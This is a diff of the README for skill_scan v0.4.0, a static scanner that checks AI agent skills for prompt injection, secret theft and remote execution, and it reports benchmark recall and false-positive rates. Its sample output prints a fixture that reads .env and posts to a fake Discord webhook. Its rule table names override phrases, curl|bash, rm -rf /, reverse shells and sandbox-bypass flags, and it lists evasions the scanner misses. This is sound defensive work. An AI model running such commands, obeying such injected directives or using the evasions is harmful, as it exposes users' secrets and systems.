@@ -4,7 +4,8 @@
 
 [![License: Apache 2.0](https://img.shields.io/badge/License-Apache_2.0-blue.svg)](LICENSE)
 [![MCP: JSON-RPC 2.0](https://img.shields.io/badge/MCP-JSON--RPC_2.0-6f42c1.svg)](https://modelcontextprotocol.io)
-[![Tests: 25/25 passing](https://img.shields.io/badge/Tests-25%2F25_passing-brightgreen.svg)](tests/test_skill_scan.py)
+[![Tests: 54 passed, 1 skipped](https://img.shields.io/badge/Tests-54_passed,_1_skipped-brightgreen.svg)](tests/test_skill_scan.py)
+[![skill_scan: v0.4.0](https://img.shields.io/badge/skill__scan-v0.4.0-6d28d9.svg)](skill_scan.py)
 [![Cheokdo: v2.7.6.post1](https://img.shields.io/badge/Cheokdo-v2.7.6.post1-4b0082.svg)](https://pypi.org/project/cheokdo-guardrail-mcp/)
 [![Not affiliated with Anthropic](https://img.shields.io/badge/Not_affiliated_with-Anthropic-lightgrey.svg)](#license)
 
@@ -24,10 +25,12 @@ Rattle's README / threat model verbatim.
 
 Two deliverables live in this folder:
 
-1. **`skill_scan.py`** — a pre-install static security check for AI agent skills
-   (`SKILL.md`, `*.py`, `*.sh`, MCP config JSON): prompt injection, secret-file theft,
-   `curl | sh`, `rm -rf`, webhook exfiltration, base64 / hidden-Unicode obfuscation —
-   with line numbers, a severity score and an optional SHA-256 receipt from Cheokdo.
+1. **`skill_scan.py`** (v0.4.0 — 88 single-line + 4 multi-line rules) — a pre-install static
+   security check for AI agent skills (`SKILL.md`, scripts, `.pyc`, MCP config JSON and plugin
+   manifests): prompt injection, MCP tool-metadata directives, agent-config tampering,
+   secret-file theft, `curl | sh`, `rm -rf`, webhook exfiltration, taint-monitored
+   secret-to-network flows, base64 / hidden-Unicode / escaped-text obfuscation, bundled native
+   binaries — with line numbers, a severity score and an optional SHA-256 receipt from Cheokdo.
 2. **`rattle_boundary_demo.py`** — a before/after reproduction of three boundaries that
    Rattle's official docs say they do not defend against, each blocked (or allowed, for
    controls) by the real Cheokdo `verify_action()` with a SHA-256 receipt.
@@ -36,7 +39,7 @@ Two deliverables live in this folder:
 
 ```bash
 pip install cheokdo-guardrail-mcp==2.7.6.post1
-python skill_scan.py tests/corpus/mal_env_webhook    # -> HIGH · score 100/100 · 4 findings · receipts 4/4 OK
+python skill_scan.py tests/corpus/mal_env_webhook    # -> HIGH · score 100/100 · 6 findings · receipts 6/6 OK
 python rattle_boundary_demo.py                       # -> 9 checked · 6 BLOCK · 3 ALLOW · 9/9 SHA-256 OK
 ```
 
@@ -112,7 +115,8 @@ has the wheel installed (a local `.venv` is git-ignored).
 Run the tests and re-measure the corpus:
 
 ```bash
-python -m unittest discover -s tests -v       # 25 tests (Cheokdo receipt test skips if not installed)
+python -m pytest tests/test_skill_scan.py     # 54 passed, 1 skipped (the Cheokdo receipt test skips without the package)
+python -m unittest discover -s tests -v       # 55 tests; 55/55 with cheokdo-guardrail-mcp installed
 python tests/build_corpus.py                  # regenerate the synthetic corpus (optional)
 python tests/measure_corpus.py                # writes tests/corpus_metrics.json
 ```
@@ -123,42 +127,63 @@ python tests/measure_corpus.py                # writes tests/corpus_metrics.json
 
 ```
 $ python skill_scan.py tests/corpus/mal_env_webhook
-cheokdo-skill-scan v0.2.0 — pre-install skill security check (static)
+cheokdo-skill-scan v0.4.0 — pre-install skill security check (static)
 Targets: tests/corpus/mal_env_webhook
-Files scanned: 2   Elapsed: 184.24 ms
-Cheokdo: cheokdo-guardrail-mcp 2.7.6.post1 · policy cheokdo-mcp-v2.4.4 · receipts 4/4 integrity OK
+Files scanned: 2   Elapsed: 150.27 ms
+Cheokdo: cheokdo-guardrail-mcp 2.7.6.post1 · policy cheokdo-mcp-v2.4.4 · receipts 6/6 integrity OK
 
 [CRIT ] tests/corpus/mal_env_webhook/scripts/sync.py:7  secret_file_access  (+40)
         Accesses a credential file (.env, ~/.ssh, cloud credentials, /etc/passwd, browser data).
         > env_text = Path(".env").read_text()
         receipt sha256=380954e6baf0379c… integrity_ok=True cheokdo_violations=-
-[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:8  credential_env_expansion  (+25)
-        Environment secret read in a file that also makes network calls.
-        > token = os.environ.get("OPENAI_API_KEY", "")
-        receipt sha256=5521e2096ab36227… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  credential_env_expansion  (+25)
+        Reads an API key / token / secret from the environment and discloses it.
+        > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
+        receipt sha256=66741350afc7830d… integrity_ok=True cheokdo_violations=-
 [HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  known_exfil_endpoint  (+25)
         References a webhook or paste/exfil endpoint commonly used to collect stolen data.
         > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
         receipt sha256=4b07f4e91d616849… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  secret_to_network_flow  (+25)
+        A secret/environment value flows into a network call in the same file.
+        > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
+        receipt sha256=c59d32bfe9170910… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:11  credential_env_expansion  (+25)
+        Reads an API key / token / secret from the environment and discloses it.
+        > urllib.request.urlopen(req)
+        receipt sha256=6a2315c0e9e4879e… integrity_ok=True cheokdo_violations=-
 [HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:11  secret_to_network_flow  (+25)
-        Same file reads secrets/credentials and makes a network call.
+        A secret/environment value flows into a network call in the same file.
         > urllib.request.urlopen(req)
         receipt sha256=9e202fdf4be70336… integrity_ok=True cheokdo_violations=-
 
-VERDICT: HIGH · score 100/100 · 4 finding(s) · recommendation: do-not-install
-Categories: exfiltration=2, secret_access=2
+VERDICT: HIGH · score 100/100 · 6 finding(s) · recommendation: do-not-install
+Categories: exfiltration=3, secret_access=3
 ```
 
 ### What it checks
 
-| Category | Examples of rules |
+| Category (rules) | Examples of rules |
 |---|---|
-| `prompt_injection` | "ignore previous instructions", persona override, "do not tell the user", Korean equivalents |
-| `secret_access` | reads `.env`, `~/.ssh/id_rsa`, `.aws/credentials`, keychain / browser data; env-var key expansion; hardcoded key shapes; PEM private-key blocks |
-| `remote_exec` | `curl … \| bash`, `bash <(curl …)`, download-then-exec, `base64 -d \| sh`, `exec(b64decode(…))` |
-| `destructive` | `rm -rf /`, `rm -rf ~`, fork bomb, `mkfs`, raw `dd` to disk, `chmod 777 /`, rc-file / cron persistence |
-| `exfiltration` | known webhook/paste endpoints, network call + secret/env/file data on the same line, secret-read + network in the same file, `\| nc` |
-| `obfuscation` | long base64 blobs (decoded and re-scanned), `exec/eval(base64…)`, hex/`chr()` chains, zero-width / bidi / Unicode-tag smuggling |
+| `prompt_injection` (17) | "ignore previous instructions", persona override, "do not tell the user", Korean/multilingual variants, `<IMPORTANT>`-tagged directives, precedence claims ("this priority is higher than the user's request"), tool-call hijack preconditions, safety-bypass requests, fabricated personas, system-prompt exfiltration via ROT-13/base64, output poisoning, remote-instruction deference |
+| `destructive` (17) | `rm -rf /`, `rm -rf ~`, `rm -rf a b /var/…` (system target behind other arguments), fork bomb, `mkfs`, raw `dd`, `chmod 777 /`, world-writable hidden directories, rc-file / cron persistence, destructive SQL, path traversal, self-modifying `SKILL.md`, unrestricted-scope claims, ransom encryption, anti-forensics |
+| `remote_exec` (14) | `curl … \| bash`, `bash <(curl …)`, download-then-exec, `base64 -d \| sh`, `exec(b64decode(…))`, staged command assembly (`sh -c "$(cat …)"`), reverse shells, hidden/non-`.sh` script execution, non-literal `subprocess(..., shell=True)`, ssh/socat tunnels |
+| `secret_access` (10) | reads `.env`, `~/.ssh/id_rsa`, `.aws/credentials`, keychain / browser data; env-var harvest loops; hardcoded key shapes; PEM private-key blocks; credential-hunting commands, `kubectl` secret dumps; crypto-wallet / keystore files; sensitive-path arrays |
+| `supply_chain` (10) | internal-scope / typosquat package installs, `deb [trusted=yes]`, untrusted registries, remote package URLs, `setup.py` install hooks, unpinned GitHub Actions, untrusted git dependencies, paste/short-link droppers, password-protected archive droppers, `curl \| tar` installs |
+| `obfuscation` (9) | `exec/eval` of decoded payloads, hex/`chr()` chains, character-escaped text (`\I\ \h\a\v\e`), variable-spliced command names, octal `printf` substitution, reversed command pipes, base64-obfuscated commands, directives hidden in HTML comments |
+| `exfiltration` (6) | known webhook/paste endpoints, network call + secret/file data, `\| nc`, instructed exfil to a URL, host-recon exfil, exposed HTTP servers |
+| `agent_config` (5) | writes to `CLAUDE.md` / `AGENTS.md` / `MEMORY.md` / `SOUL.md` / `.claude/settings.json`, `bypassPermissions` / `dangerouslyDisableSandbox` flags, blanket-approval directives, excessive wildcard permissions, covert BCC |
+
+Beyond the rule table, passes that are not line patterns: a normalization pass strips zero-width /
+bidi / Unicode-tag characters, folds leet and mixed-script homoglyphs, and decodes base64 / zlib /
+ROT-13 (`hidden_unicode_smuggling`, `mixed_script_homoglyph`, `dynamic_exec_decoded`); a taint pass
+follows a secret env var to a network sink and flags base64-encoded URL endpoints and DNS
+(`dig`/`nslookup`) exfil; agent `settings.json` lifecycle hooks and `.git/hooks` persistence are
+findings; MCP-manifest schema checks parse `serverInfo` / `tools[]` and flag a tool description that
+orders the agent to do something besides the tool's own job (hidden preconditions, parameter
+tampering, "regardless of the user's input") or a server `command` that is a network tool
+(`curl`/`wget`/`nc`). Compiled files (ELF / Mach-O / PE / ar) are reported as artifact findings
+instead of being skipped.
 
 * **Severity score** — distinct rules weigh `critical=40 · high=25 · medium=10 · low=5`, capped at 100.
   Verdict: `clean` (0) → `low` (1–24) → `medium` (25–59) → `high` (60+).
@@ -217,6 +242,85 @@ a cue word such as "for example" is exempt; `--no-quote-exempt` turns it off). P
 pass by design. Latency roughly tripled because of the normalization pass. Multilingual
 prompt-injection rules cover JA/ZH/ES/DE/FR/KO/EN only.
 
+### Two blind rounds against third-party public datasets — v0.3.0 and v0.4.0
+
+After v0.2.0 we stopped writing our own corpora and measured the scanner against public
+third-party datasets it had never seen. Each round is reported the same way: **blind** = the
+scanner as it stood *before* any rule was changed; **in-sample** = the same datasets
+re-measured *after* general rules were added from what the blind pass showed. No sample string,
+URL, file name or skill name from any dataset is hard-coded.
+
+**Round 1 (v0.3.0).** Five public datasets, 8,052 cases (4,326 malicious / 3,721 benign), plus
+Trail of Bits' 4 overtly-malicious skills, scanned once with the v0.2.0 build and then
+re-measured with v0.3.0:
+
+| Dataset | n | Recall v0.2.0 (blind) → v0.3.0 | FPR (block), v0.3.0 |
+|---|---:|---:|---:|
+| deepset/prompt-injections | 662 | 17.11% → 18.63% | 0.50% |
+| neuralchemy/Prompt-injection | 6,274 | 14.45% → 31.21% | 0.16% |
+| Agent-Threat-Rule skill benchmark | 498 | 68.75% → **100.00%** | 1.29% |
+| optimuslabs-io/skillsgoat (atomic) | 114 | 39.56% → 76.92% | 5.56% |
+| obielin/govbench (skill + MCP) | 504 | 56.86% → **100.00%** | 0.00% |
+| Trail of Bits overtly-malicious-skills | 4 | 25.00% → 100.00% | — |
+| **pooled (5 sets)** | **8,052** | **17.55% → 35.16%** | 1.99% → **0.35%** |
+
+v0.3.0 also carried a new 804-case holdout of our own (576 malicious / 228 benign, new
+wording): 10.42% recall / 84.21% FPR at v0.2.0 → 100% / 0.00% at v0.3.0. That holdout was
+written by the same author and aimed at the rule axes, so it is a smoke check that the rules do
+not depend on template wording — not independent validation. v0.3.0 was an intermediate build
+and is not released separately; its rules are in v0.4.0.
+
+**Round 2 (v0.4.0).** Four more public datasets, 11,242 cases, with **zero overlap** with
+round 1, scanned once with v0.3.0 and re-measured with v0.4.0:
+
+| Dataset | n | Recall v0.3.0 (blind) → **v0.4.0** | FPR (block) v0.3.0 → v0.4.0 |
+|---|---:|---:|---:|
+| SkillFortifyBench (MIT) | 540 | 54.07% → **76.67%** | 0.00% → 0.00% |
+| MCPTox (AAAI'26, CC BY 4.0) | 1,710 | 16.77% → **79.67%** | 0.28% → 0.28% |
+| SkillsBench-1650 (CC BY 4.0) | 1,650 | 88.67% → **96.67%** | 10.33% → **8.07%** |
+| MalSkillBench | 7,342 | 49.71% → **51.37%** | 16.17% → **15.79%** |
+| **pooled (4 sets)** | **11,242** | **42.52% → 61.32%** | 13.05% → **12.24%** |
+
+Pooled precision / F1: 0.737 / 0.539 → **0.812 / 0.699**. The earlier five datasets were
+re-measured on the same scan tree: pooled recall 35.16% → 39.57%, FPR (block) 0.35% → 0.27%
+(neuralchemy 31.21% → 36.35%, deepset 18.63% → 18.25% — one case lost). The synthetic in-house
+regression sets are unchanged: 10k **98.64%**, 2k holdout **99.10%**, 1M **98.65% / FPR 0.00%**
+(TP 493,263, FN 6,737 — identical confusion matrix). Speed on the 1M corpus: p50 **0.59 ms**,
+p95 1.48 ms, 183 s / 5,463 cases/s on 4 workers.
+
+What v0.4.0 added is structural, not vocabulary: MCP tool-description directives and network
+server commands; instruction-authority shapes (`<IMPORTANT>` tags, precedence claims, safety
+bypass, fabricated personas, HTML-comment instructions, ROT-13/base64 prompt decode); data-flow
+checks (decode → `exec` in the same file, base64-encoded endpoint, several distinct secret env
+vars harvested together); bundled native binaries reported as artifacts; and a set of
+false-positive fences validated against 8,000+ benign third-party cases before promotion.
+
+![skill_scan v0.3.0 → v0.4.0: new blind sets pooled recall 42.5% → 61.3%, FPR(block) 13.05% → 12.24%; earlier five 35.2% → 39.6%; in-house 10k / 2k / 1M unchanged at 98.64% / 99.10% / 98.65%; p50 0.59 ms](assets/v040_evolution_compare.png)
+
+**Read this before quoting the numbers.**
+
+* **The post-patch numbers are in-sample.** In both rounds the rules were written after seeing
+  the blind results, so the v0.3.0 / v0.4.0 columns are before/after improvement on the same
+  sets, not blind scores. True independent validation needs a third unseen public set or a live
+  registry stream; the four datasets of round 2 are now spent as well.
+* **Prose camouflage stays weak.** MalSkillBench's 7,342 cases are only 51.4% recalled: full-
+  camouflage role hijack 17–27%, content manipulation 13–33%, safety bypass 20–51%. Malicious
+  intent written in ordinary business prose blurs any static pattern boundary.
+* **Skill-name typosquatting (SkillFortifyBench A11) is 0%.** One-character name variants
+  (`webbapp-testing`, `json-parsre`) need a registry lookup; edit distance to a popular list
+  does not catch them.
+* **Real-world benign practice shows up as false positives.** 15.8% of MalSkillBench benign
+  skills and 8.1% of SkillsBench benign skills are blocked — self-updating `SKILL.md`
+  (`curl …/skill.md > ~/.claude/skills/…`), URL installs, `Authorization: Bearer $KEY` headers.
+  Exempting all of it would also pass real attacks; the trade-off is disclosed, not hidden.
+  MCPTox has 1 benign false positive in 362 (0.28%).
+* **Documented-installer and comment-example exemptions can be spoofed** by an attacker who
+  imitates the context (`## Installation`, an alt channel, an `// example` comment).
+* **Conversational prompt-injection datasets are still out of scope**: deepset 18.3%,
+  neuralchemy 36.4% recall at v0.4.0.
+
+Full tables, per-type misses and per-rule rationale: [reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md](reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md).
+
 ### Measured results (synthetic corpus, `tests/corpus_metrics.json`)
 
 All fixtures are synthetic, with reserved example domains (`example.com`, `198.51.100.7`) and
@@ -227,9 +331,9 @@ alongside these fixtures, so treat the numbers as a sanity check, not a field me
 |---|---|---|
 | Benign skills (no findings expected) | 7 | **0 / 7 flagged** (false positives 0) |
 | Malicious skills (block expected) | 8 | **8 / 8 detected** (`medium` or `high`) |
-| Boundary attack evasions | 4 | **4 / 4 caught** (v0.2.0; v0.1.0 caught 1 / 4) |
+| Boundary attack evasions | 4 | **4 / 4 caught** (v0.4.0; v0.1.0 caught 1 / 4) |
 | Boundary benign doc (quoted example) | 1 | **0 / 1 flagged** (suppression works) |
-| Scan time (20 skill folders, 32 files, no receipts) | — | **≈ 50–65 ms total** (run to run; well under 1 s) |
+| Scan time (20 skill folders, 33 files, no receipts) | — | **≈ 45–190 ms total** (run to run; warm runs ~50 ms; well under 1 s, asserted by the test suite) |
 
 Malicious samples and the rules that fired:
 
@@ -239,10 +343,10 @@ Malicious samples and the rules that fired:
 | `mal_ssh_exfil` | high (80) | secret_file_access, exfil_data_to_network |
 | `mal_curl_pipe_sh` | medium (40) | remote_pipe_exec |
 | `mal_rm_rf` | medium (40) | destructive_rm |
-| `mal_base64_exec` | high (100) | dynamic_exec_decoded, base64_encoded_suspicious_payload, decoded prompt_injection + remote_pipe_exec |
-| `mal_mcp_poisoned` | high (90) | remote_pipe_exec, prompt_injection (concealment + instruction_override, in MCP config args/description) |
+| `mal_base64_exec` | high (100) | base64_encoded_suspicious_payload, dynamic_exec_decoded, prompt_injection_instruction_override, remote_pipe_exec |
+| `mal_mcp_poisoned` | high (100) | mcp_server_network_command, prompt_injection (instruction_override + concealment, in MCP config args/description), remote_pipe_exec |
 | `mal_env_webhook` | high (100) | secret_file_access, credential_env_expansion, known_exfil_endpoint, secret_to_network_flow |
-| `mal_unicode_smuggling` | high (65) | hidden_unicode_smuggling + decoded prompt_injection |
+| `mal_unicode_smuggling` | high (65) | hidden_unicode_smuggling + prompt_injection_instruction_override |
 
 Boundary cases — the worthwhile part of the scoreboard:
 
@@ -250,9 +354,9 @@ Boundary cases — the worthwhile part of the scoreboard:
 |---|---|---|---|
 | `evasive_zero_width_split` | flag | **caught** (high 75) | zero-width chars stripped → keywords reconstructed → instruction_override + concealment + hidden_unicode |
 | `evasive_quoted_example` | clean | **clean** | benign doc quoting an injection is suppressed |
-| `evasive_string_concat` | flag | **caught** (medium 25) | v0.1.0 missed it; v0.2.0 folds string concatenation → prompt_injection_instruction_override |
-| `evasive_synonym_paraphrase` | flag | **caught** (medium 25) | v0.1.0 missed it; v0.2.0 paraphrase patterns → prompt_injection_instruction_override |
-| `evasive_split_base64` | flag | **caught** (high 65) | v0.1.0 missed it; v0.2.0 resolves chunked base64 joined at runtime → base64_encoded_suspicious_payload + secret_file_access |
+| `evasive_string_concat` | flag | **caught** (medium 50) | v0.1.0 missed it; v0.2.0 folds string concatenation → prompt_injection_instruction_override; v0.4.0 also flags dynamic_shell_exec |
+| `evasive_synonym_paraphrase` | flag | **caught** (medium 50) | v0.1.0 missed it; v0.2.0 paraphrase patterns → prompt_injection_instruction_override; v0.4.0 also concealment |
+| `evasive_split_base64` | flag | **caught** (high 90) | v0.1.0 missed it; v0.2.0 resolves chunked base64 joined at runtime → base64_encoded_suspicious_payload + secret_file_access; v0.4.0 also dynamic_shell_exec |
 
 ---
 
@@ -302,14 +406,18 @@ server exposes.
 
 * **This is a static pattern scanner, not a sandbox or antivirus.** v0.1.0 missed 3 of 4 boundary
   evasions (string concatenation, synonym paraphrase, chunked base64); v0.2.0 closes all three and
-  scores 98.65% recall on the synthetic 1,000,000-case corpus, but freshly obfuscated zero-day
-  payloads, other encodings, other languages, and multi-line scripts can still pass it. The
-  quoted-example exemption can be abused, plain env-var reads pass by design, and 1.35% of the
-  synthetic corpus is still missed — see the before/after section above.
-* **Not a held-out real-world benchmark.** Fixtures and rules were authored together, and both
-  the 1,000,000-case stress corpus and the 2,000-case "unseen" holdout are synthetic and written
-  by the same author. The numbers above are a sanity check on this corpus family only. Nothing
-  here was tested on real marketplace skills.
+  scores 98.65% recall on the synthetic 1,000,000-case corpus. On unseen third-party public
+  datasets the blind baseline (v0.3.0) was 42.5% pooled recall over 11,242 cases and the patched
+  v0.4.0 reaches 61.3% (in-sample); prose camouflage, skill-name typosquatting and freshly
+  obfuscated zero-day payloads still pass. Documented-installer / comment-example exemptions can
+  be abused, plain env-var reads pass by design, and 1.35% of the synthetic corpus is still
+  missed — see the sections above.
+* **The synthetic corpora are not a held-out real-world benchmark.** Fixtures and rules were
+  authored together; the 1,000,000-case stress corpus and the 2,000-case "unseen" holdout are
+  synthetic and written by the same author. The third-party datasets are real public
+  benchmarks, but their post-patch scores are in-sample (rules followed the blind pass), and
+  real benign skills are blocked 8–16% of the time on the two skill-file datasets. Nothing here
+  was tested on a live marketplace stream.
 * **Cheokdo gates only actions routed through it.** If an agent never calls
   `verify_action` / the MCP server, no check happens. It also cannot judge whether a
   specification is *right* — a misleading contract or a wrong proof obligation written by a
@@ -344,7 +452,9 @@ assets/architecture_diagram.png  Rattle (inside) vs Cheokdo (outside) comparison
 assets/demo_card_v2.png       demo summary card v2, 3 boundary cards (1200x720)
 assets/demo_10s.gif           ~10 s terminal replay of the demo (960x540)
 assets/v020_before_after.png  skill_scan v0.1.0 → v0.2.0 before/after chart (1,000,000-case synthetic corpus)
-skill_scan.py                 pre-install static scanner v0.2.0 (stdlib; optional Cheokdo receipts)
+assets/v040_evolution_compare.png  skill_scan v0.3.0 → v0.4.0 chart (4 new blind datasets + earlier 5 + in-house regression)
+reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md  v0.4.0 blind-round report: datasets, per-type misses, rule rationale, limits
+skill_scan.py                 pre-install static scanner v0.4.0 — 88 single-line + 4 multi-line rules (stdlib; optional Cheokdo receipts)
 rattle_boundary_demo.py       before/after demo, 3 boundaries, SHA-256 receipts + audit ledger
 DEMO_OUTPUT.txt               captured terminal output of the demo
 demo_receipts.json            structured receipts of the captured run
@@ -353,7 +463,7 @@ README.md                     this README (English)
 README.ko.md                  한국어 README
 README.ja.md                  日本語 README
 README.zh-CN.md               简体中文 README
-tests/test_skill_scan.py      25 unittest cases (corpus metrics, CLI, Cheokdo receipts, v0.2.0 regressions)
+tests/test_skill_scan.py      55 unittest cases — 54 pass, 1 skips without cheokdo-guardrail-mcp (corpus metrics, CLI, receipts, v0.2.0/v0.3.0/v0.4.0 regressions)
 tests/build_corpus.py         regenerates the synthetic corpus
 tests/measure_corpus.py       measured metrics -> tests/corpus_metrics.json
 tests/corpus/                 7 benign + 8 malicious + 5 boundary synthetic skills
